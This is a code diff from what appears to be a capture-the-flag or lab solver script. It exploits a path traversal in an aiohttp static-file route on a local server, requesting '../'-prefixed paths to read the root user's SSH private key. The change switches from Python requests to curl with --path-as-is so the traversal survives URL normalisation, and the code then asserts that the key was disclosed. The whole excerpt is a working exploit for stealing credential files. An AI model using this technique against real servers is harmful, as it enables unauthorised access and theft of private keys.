@@ -139,9 +139,14 @@ _space_group_magn.name_BNS  "P  n'  m  a'  "
         private_key = None
         for depth in (3, 4, 5):
             traversal = "/assets/" + "../" * depth + "root/.ssh/id_rsa"
-            result = requests.get("http://127.0.0.1:18888" + traversal, timeout=10)
-            if result.status_code == 200 and "PRIVATE KEY" in result.text:
-                private_key = result.text
+            result = subprocess.run(
+                ["curl", "--path-as-is", "-fsS", "--max-time", "8", "http://127.0.0.1:18888" + traversal],
+                capture_output=True,
+                text=True,
+                timeout=10,
+            )
+            if result.returncode == 0 and "PRIVATE KEY" in result.stdout:
+                private_key = result.stdout
                 break
         assert private_key, "aiohttp static traversal did not disclose the root SSH private key"
         key_path = pathlib.Path("/tmp/chemistry-root-key")
